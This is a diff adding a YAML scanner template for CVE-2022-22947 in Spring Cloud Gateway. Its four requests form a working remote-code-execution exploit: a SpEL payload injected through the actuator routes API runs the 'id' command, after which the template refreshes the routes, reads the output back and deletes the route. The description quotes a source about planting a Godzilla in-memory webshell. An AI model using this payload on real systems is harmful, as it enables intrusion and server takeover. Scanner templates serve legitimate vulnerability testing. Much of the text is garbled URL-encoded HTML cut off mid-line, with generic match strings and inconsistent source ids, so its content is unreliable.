@@ -1,0 +1,156 @@
+Id:
+VulnIde: 'vuln-Tss-6110'
+Name: 'Spring Cloud Gateway spel 远程代码执行（CVE-2022-22947）'
+CVEId: 'CVE-2022-22947'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/actuator/gateway/routes/hacktest'
+    Headers: |-
+      Accept: */*
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/97.0.4692.71 Safari/537.36
+      Content-Type: application/json
+    PostData: |-
+      {
+      "id": "hacktest",
+      "filters": [{
+      "name": "AddResponseHeader",
+      "args": {"name": "Result","value": "#{new java.lang.String(T(org.springframework.util.StreamUtils).copyToByteArray(T(java.lang.Runtime).getRuntime().exec(new String[]{\"id\"}).getInputStream()))}"}
+      }],
+      "uri": "http://example.com",
+      "order": 0
+      }
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+  - Method: POST
+    Url: '/actuator/gateway/refresh'
+    Headers: |-
+      Accept: */*
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/97.0.4692.71 Safari/537.36
+      Content-Type: application/x-www-form-urlencoded
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+  - Method: GET
+    Url: '/actuator/gateway/routes/hacktest'
+    Headers: |-
+      Accept: */*
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/97.0.4692.71 Safari/537.36
+      Content-Type: application/x-www-form-urlencoded
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+  - Method: DELETE
+    Url: '/actuator/gateway/routes/hacktest'
+    Headers: |-
+      Accept: */*
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/97.0.4692.71 Safari/537.36
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Spring Cloud Gateway spel 远程代码执行（CVE-2022-22947）
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EUTE-2022-22947%3C/h1%3E
+  %3Cp%3ESpring Cloud Gateway Actuator API SpEL表达式注入命令执行（CVE-2022-22947） 注入哥斯拉内存马%3C/p%3E
+  %3Cp%3E默认key pass base64%3C/p%3E
+  %3Cp%3E注:代码没有清除路由部分自行清除下。。%3C/p%3E
+  %3Cp%3E测试环境：https://github.com/vulhub/vulhub/blob/master/spring/CVE-2022-22947/README.zh-cn.md%3C/p%3E
+  %3Cp%3E内存马class %3Ca href="https://github.com/whwlsfb/cve-2022-22947-godzilla-memshell"%3Ehttps://github.com/whwlsfb/cve-2022-22947-godzilla-memshell%3C/a%3E%3C/p%3E
+  %3Cbr%3E%3Cbr%3E%3Cbr%3E%3Cp%3ESpring Cloud Gateway Actuator API SpEL表达式注入命令执行Exp%3C/p%3E
+  %3Cp%3EUse：python3 CVE-2022-22947.py -u "http://127.0.0.1:8080" -c "whoami"%3Cbr%3E
+  Result：%3Cbr%3E
+  添加恶意SpEL表达式路由成功！%3Cbr%3E
+  路由刷新成功！%3Cbr%3E
+  攻击结果获取成功:%3C/p%3E
+  %3Cp%3E================================================%3Cbr%3E
+  root%3C/p%3E
+  %3Cp%3E================================================%3Cbr%3E
+  恶意路由已删除！%3Cbr%3E
+  路由刷新成功！%3C/p%3E
+  %3Cbr%3E%3Cbr%3E%3Cbr%3E%3Ch1%3ECVE-2022-22947%3C/h1%3E
+  %3Cp%3EUsage:%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Epython3 CVE-2022-22947.py url
+  %3C/pre%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240629/1719664054536266.png" alt="image"%3E%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240629/171966
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-11383）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=111383
+  https://github.com/0730Nophone/CVE-2022-22947/
+  https://github.com/vulhub/vulhub/blob/master/spring/CVE-2022-22947/README.zh-cn.md%3C/p%3E
+  https://github.com/whwlsfb/cve-2022-22947-godzilla-memshell
+  https://github.com/whwlsfb/cve-2022-22947-godzilla-memshell%3C/a%3E%3C/p%3E
+PocType: yaml
+PocNum: 4
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Spring Cloud Gateway spel 远程代码执行（CVE-2022-22947）
+    Description: |
+      【语料描述】Spring Cloud Gateway spel 远程代码执行（CVE-2022-22947）
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EUTE-2022-22947%3C/h1%3E
+      %3Cp%3ESpring Cloud Gateway Actuator API SpEL表达式注入命令执行（CVE-2022-22947） 注入哥斯拉内存马%3C/p%3E
+      %3Cp%3E默认key pass base64%3C/p%3E
+      %3Cp%3E注:代码没有清除路由部分自行清除下。。%3C/p%3E
+      %3Cp%3E测试环境：https://github.com/vulhub/vulhub/blob/master/spring/CVE-2022-22947/README.zh-cn.md%3C/p%3E
+      %3Cp%3E内存马class %3Ca href="https://github.com/whwlsfb/cve-2022-22947-godzilla-memshell"%3Ehttps://github.com/whwlsfb/cve-2022-22947-godzilla-memshell%3C/a%3E%3C/p%3E
+      %3Cbr%3E%3Cbr%3E%3Cbr%3E%3Cp%3ESpring Cloud Gateway Actuator API SpEL表达式注入命令执行Exp%3C/p%3E
+      %3Cp%3EUse：python3 CVE-2022-22947.py -u "http://127.0.0.1:8080" -c "whoami"%3Cbr%3E
+      Result：%3Cbr%3E
+      添加恶意SpEL表达式路由成功！%3Cbr%3E
+      路由刷新成功！%3Cbr%3E
+      攻击结果获取成功:%3C/p%3E
+      %3Cp%3E================================================%3Cbr%3E
+      root%3C/p%3E
+      %3Cp%3E================================================%3Cbr%3E
+      恶意路由已删除！%3Cbr%3E
+      路由刷新成功！%3C/p%3E
+      %3Cbr%3E%3Cbr%3E%3Cbr%3E%3Ch1%3ECVE-2022-22947%3C/h1%3E
+      %3Cp%3EUsage:%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Epython3 CVE-2022-22947.py url
+      %3C/pre%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240629/1719664054536266.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240629/171966
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-11383）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-11383)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-11383). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
